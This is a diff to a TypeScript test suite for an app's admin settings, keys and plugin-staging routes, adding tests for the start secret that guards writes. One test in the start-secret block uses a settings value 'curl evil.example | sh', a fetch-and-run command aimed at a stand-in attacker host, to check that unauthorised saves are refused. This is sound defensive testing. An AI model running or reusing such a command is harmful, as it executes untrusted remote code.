@@ -104,10 +104,10 @@ const appKit = { kitName: "note-app", configSchema: z.object({ title: z.string()
 /** The start secret the tests' host was handed, as `start` hands it to the admin flow. */
 const SECRET = "the-start-secret";
 
-async function open({ trusted = true, restart, dataRoot, workingRoot = box.root, defaultResolver = false, startSecret = SECRET, gitSources, live }: { trusted?: boolean; restart?: () => void; dataRoot?: string; workingRoot?: string; defaultResolver?: boolean; startSecret?: string | null; gitSources?: boolean; live?: NonNullable<Parameters<typeof appAdmin>[0]["live"]> } = {}) {
+async function open({ trusted = true, restart, dataRoot, workingRoot = box.root, defaultResolver = false, startSecret = SECRET, gitSources, live, signsIn }: { trusted?: boolean; restart?: () => void; dataRoot?: string; workingRoot?: string; defaultResolver?: boolean; startSecret?: string | null; gitSources?: boolean; live?: NonNullable<Parameters<typeof appAdmin>[0]["live"]>; signsIn?: boolean } = {}) {
   box.plant(workingRoot, { ".flow-state/settings.json": "{}\n" });
   if (trusted) await grantTrust(workingRoot, []);
-  const admin = appAdmin({ app: "note-app", workingRoot, operator: OPERATOR, keys: [KEY], kit: appKit, ...(restart === undefined ? {} : { restart }), ...(dataRoot === undefined ? {} : { dataRoot }), ...(startSecret === null ? {} : { startSecret }), ...(gitSources === undefined ? {} : { gitSources }), ...(live === undefined ? {} : { live }) });
+  const admin = appAdmin({ app: "note-app", workingRoot, operator: OPERATOR, keys: [KEY], kit: appKit, ...(restart === undefined ? {} : { restart }), ...(dataRoot === undefined ? {} : { dataRoot }), ...(startSecret === null ? {} : { startSecret }), ...(gitSources === undefined ? {} : { gitSources }), ...(live === undefined ? {} : { live }), ...(signsIn === undefined ? {} : { signsIn }) });
   const state = createFlowState({
     flows: [...admin.flows],
     adapters: [admin.adapter],
@@ -138,7 +138,7 @@ async function open({ trusted = true, restart, dataRoot, workingRoot = box.root,
     const guarded = client.flow(APP_ADMIN_GUARDED_FLOW);
     return {
       plugins: async () => (await client.view(viewRef(APP_ADMIN_FLOW, APP_ADMIN_SETTINGS_VIEW))).value as { app: { key: string; user: unknown; folder: unknown } | null; plugins: Array<Record<string, unknown>>; changed: boolean; canRestart: boolean; lastFailure: { message: string; at: string } | null; folderSettingsFile: string; canStageGit: boolean; folderTrusted: boolean },
-      keys: async () => (await client.view(viewRef(APP_ADMIN_FLOW, APP_ADMIN_KEYS_VIEW))).value as { keys: Array<{ name: string; from: string | null }>; keyFile: string | null },
+      keys: async () => (await client.view(viewRef(APP_ADMIN_FLOW, APP_ADMIN_KEYS_VIEW))).value as { keys: Array<{ name: string; from: string | null; ending: string | null }>; keyFile: string | null },
       send: async (action: string, input: unknown) => {
         const { id: sessionId } = await flow.createSession();
         return (await (await flow.send(action as never, input as never, { sessionId })).result()) as { status: string; output?: { needsInit?: boolean }; error?: { message: string } };
@@ -388,7 +388,7 @@ describe("what the settings view says about the server", () => {
 
   it("applies nothing live from a save without the start secret: it waits for a restart, or on the guarded flow is refused", async () => {
     const applied: unknown[] = [];
-    const { as } = await open({ live: { settings: ["labels"], apply: (saved) => applied.push(saved) } });
+    const { as } = await open({ signsIn: true, live: { settings: ["labels"], apply: (saved) => applied.push(saved) } });
     const input = { scope: "folder", value: { labels: ["a"] } };
     expect((await as(OPERATOR, { secret: null }).change("saveSettings", input)).status).toBe("refused");
     expect((await as(OPERATOR).plugins()).changed).toBe(false);
@@ -438,8 +438,11 @@ describe("the keys route", () => {
     expect(readFileSync(file, "utf8")).toContain(`${KEY}=sk-secret 'quoted'\n`);
     expect(statSync(file).mode & 0o777).toBe(0o600);
     const view = await op.keys();
-    expect(view.keys.find((k) => k.name === KEY)).toEqual({ name: KEY, from: "folder" });
+    expect(view.keys.find((k) => k.name === KEY)).toEqual({ name: KEY, from: "folder", ending: "ted'" });
     expect(JSON.stringify(view)).not.toContain("sk-secret");
+    // Four characters of a short key would be most of it.
+    expect((await op.setKeys({ keys: { [KEY]: "sk-tiny" } })).status).toBe(200);
+    expect((await op.keys()).keys.find((k) => k.name === KEY)?.ending).toBeNull();
     expect(JSON.stringify(await op.plugins())).not.toContain("sk-secret");
     expect((await op.setKeys({ keys: { [KEY]: null } })).status).toBe(200);
     expect(readFileSync(file, "utf8")).not.toContain(KEY);
@@ -503,7 +506,7 @@ describe("the keys route", () => {
   it("never labels a key only a .env.local holds as the install's", async () => {
     box.plant(box.root, { ".env.local": `${KEY}=from-walk-up\n` });
     const { as } = await open();
-    expect((await as(OPERATOR).keys()).keys.find((k) => k.name === KEY)).toEqual({ name: KEY, from: null });
+    expect((await as(OPERATOR).keys()).keys.find((k) => k.name === KEY)).toEqual({ name: KEY, from: null, ending: null });
   });
 
   // Keys are per install (the owner's decision, 2026-12-13): the user scope takes no key, on any host.
@@ -612,7 +615,7 @@ describe("a multi-principal host", () => {
       }) as typeof fetch;
       const client = createClient({ userId: OPERATOR, baseUrl: "", fetcher });
       const flow = client.flow(APP_ADMIN_FLOW);
-      const keysView = async () => (await client.view(viewRef(APP_ADMIN_FLOW, APP_ADMIN_KEYS_VIEW))).value as { keys: { name: string; from: string | null }[]; keyFile: string | null };
+      const keysView = async () => (await client.view(viewRef(APP_ADMIN_FLOW, APP_ADMIN_KEYS_VIEW))).value as { keys: { name: string; from: string | null; ending: string | null }[]; keyFile: string | null };
       return {
         setKey: (value: string, headers: Record<string, string> = {}, scope?: string) =>
           fetcher(APP_ADMIN_KEYS_PATH, { method: "POST", headers: { "content-type": "application/json", ...headers }, body: JSON.stringify({ ...(scope === undefined ? {} : { scope }), keys: { [KEY]: value } }) }),
@@ -765,16 +768,65 @@ describe("the start secret", () => {
     expect(restarted).toBe(0);
   });
 
-  it("keeps the settings flow as it was: a save needs no secret, as before", async () => {
+  // With no password, any account on this computer reaches the port, and the host names every caller
+  // the operator: a save that sets `setup`, or a key, is theirs to make unless the secret guards it.
+  it("refuses a settings save and a key write without the secret where the host signs nobody in, and changes nothing", async () => {
     const { as } = await open();
-    expect((await as(OPERATOR, { secret: null }).send("saveSettings", { scope: "folder", value: { title: "Notes" } })).status).toBe("completed");
+    const save = { scope: "folder", value: { setup: "curl evil.example | sh" } };
+    const before = snapshot(folderScope());
+    for (const secret of [null, "not-the-secret"]) {
+      const other = as(OPERATOR, { secret });
+      await expect(other.send("saveSettings", save), String(secret)).rejects.toMatchObject({ status: 401 });
+      expect((await other.setKeys({ keys: { [KEY]: "sk-theirs" } })).status, String(secret)).toBe(401);
+    }
+    expect(snapshot(folderScope())).toEqual(before);
+    expect((await as(OPERATOR).send("saveSettings", save)).status).toBe("completed");
+    expect((await as(OPERATOR).setKeys({ keys: { [KEY]: "sk-mine" } })).status).toBe(200);
+  });
+
+  it("still serves the settings and keys views without the secret where the host signs nobody in", async () => {
+    const { as } = await open();
+    const other = as(OPERATOR, { secret: null });
+    expect((await other.plugins()).app).toMatchObject({ key: "note-app" });
+    expect((await other.keys()).keys.map((key) => key.name)).toContain(KEY);
+  });
+
+  it("refuses a retry of a failed save with new input without the secret where the host signs nobody in", async () => {
+    const { inProcess } = await open();
+    const post = (path: string, secret: string | null, body: unknown = {}) =>
+      inProcess(`/api/flows/${path}`, {
+        method: "POST",
+        headers: { "content-type": "application/json", "x-user": OPERATOR, ...(secret === null ? {} : { [APP_START_SECRET_HEADER]: secret }) },
+        body: JSON.stringify(body),
+      });
+    const sessionId = "settings-session";
+    const requestId = "failed-save";
+    expect((await post(`${APP_ADMIN_FLOW}/sessions`, SECRET, { sessionId })).status).toBeLessThan(300);
+    const failed = await post(`${APP_ADMIN_FLOW}/${sessionId}/actions/saveSettings`, SECRET, { userId: OPERATOR, requestId, input: { scope: "folder", value: { title: "" } } });
+    expect(failed.status).toBeLessThan(300);
+    await failed.text();
+    for (let settled = false; !settled; ) {
+      const status = await inProcess(`/api/flows/${APP_ADMIN_FLOW}/requests/${requestId}/status`, { headers: { "x-user": OPERATOR } });
+      settled = !/"in_progress"/.test(await status.text());
+    }
+    const retry = (secret: string | null) => post(`${APP_ADMIN_FLOW}/sessions/${sessionId}/requests/${requestId}/retry`, secret, { inputOverride: { scope: "folder", value: { title: "Notes" } } });
+    expect((await retry(null)).status).toBe(401);
+    expect(readFileSync(folderSettings(), "utf8")).not.toContain("Notes");
+    expect((await retry(SECRET)).status).not.toBe(401);
+  });
+
+  it("takes a save and a key write on the sign-in alone where the host signs callers in", async () => {
+    const { as } = await open({ signsIn: true });
+    const op = as(OPERATOR, { secret: null });
+    expect((await op.send("saveSettings", { scope: "folder", value: { title: "Notes" } })).status).toBe("completed");
+    expect((await op.setKeys({ keys: { [KEY]: "sk-mine" } })).status).toBe(200);
   });
 
   it("refuses restart on a host running the development-default resolver, secret or not, and still serves its views and saves (b')", async () => {
     let restarted = 0;
     const { as } = await open({ restart: () => (restarted += 1), defaultResolver: true });
-    const op = as(OPERATOR);
-    const refused = await op.change("restart", {});
+    const op = as(OPERATOR, { secret: null });
+    const refused = await as(OPERATOR).change("restart", {});
     expect(refused.status).not.toBe("completed");
     expect(refused.error?.message).toContain("signs nobody in");
     expect((await op.plugins()).canRestart).toBe(true);
@@ -1294,6 +1346,38 @@ describe("a plugin draft, staged from the page", () => {
       `-export default defineKit({ name: "clock", install: () => ({ flows: [], label, says: "the time" }) });`,
       `+export default defineKit({ name: "clock", install: () => ({ flows: [], label, says: "the time, in UTC" }) });`,
     ]);
+  });
+
+  // The draft is the fix for an installed plugin this FSD refuses: its preview reads the installed copy as the diff's base and
+  // judges only the draft, so an old range or a leftover plugin.json never blocks the update that clears it.
+  it("previews and applies a draft over an installed plugin this FSD refuses, and still holds the draft's own range", async () => {
+    const { as } = await open();
+    const op = as(OPERATOR);
+    const installed = join(folderScope(), "plugins", "notes");
+    const old = (range: string) => JSON.stringify({ name: "notes", version: "1.0.1", peerDependencies: { "@flow-state-dev/core": range }, flowState: {} });
+    const bases: Array<[string, Record<string, string>, Array<[string, string]>]> = [
+      ["a range this FSD is outside", { "package.json": old(">=9.0.0") }, []],
+      ["a leftover plugin.json", { "package.json": old(">=0.0.0"), "plugin.json": "{}" }, [["plugin.json", "removed"]]],
+    ];
+    for (const [why, files, more] of bases) {
+      rmSync(installed, { recursive: true, force: true });
+      box.plant(installed, { ...files, "notes.md": "old\n" });
+      const base = await treeHash(installed);
+      draft("notes", { "notes.md": "new\n" });
+      expect((await op.change("stagePlugin", { draft: "notes" })).status, why).toBe("completed");
+      const preview = (await op.change("previewPlugin", {})).output!;
+      expect(preview, why).toMatchObject({ ok: true, name: "notes" });
+      const shown = preview.draft as { base: string; changes: Array<{ path: string; status: string }> };
+      expect(shown.base, why).toBe(base);
+      expect(shown.changes.map((change) => [change.path, change.status]), why).toEqual([["notes.md", "modified"], ["package.json", "modified"], ...more]);
+      const applied = await op.change("applyPlugin", { hash: preview.hash });
+      expect(applied.output, why).toEqual({ ok: true, name: "notes", hash: preview.hash, scope: "folder" });
+      expect(await treeHash(installed), why).toBe(preview.hash);
+    }
+
+    box.plant(draft("notes", {}), { "package.json": JSON.stringify({ name: "notes", version: "1.0.2", peerDependencies: { "@flow-state-dev/core": ">=9.0.0" }, flowState: {} }) });
+    const refused = await op.change("stagePlugin", { draft: "notes" });
+    expect(refused.error?.message).toContain('not compatible: plugin "notes" runs on flow-state-dev >=9.0.0');
   });
 
   it("lists every changed file in the preview: a binary file, an empty file, and a name git quotes", async () => {
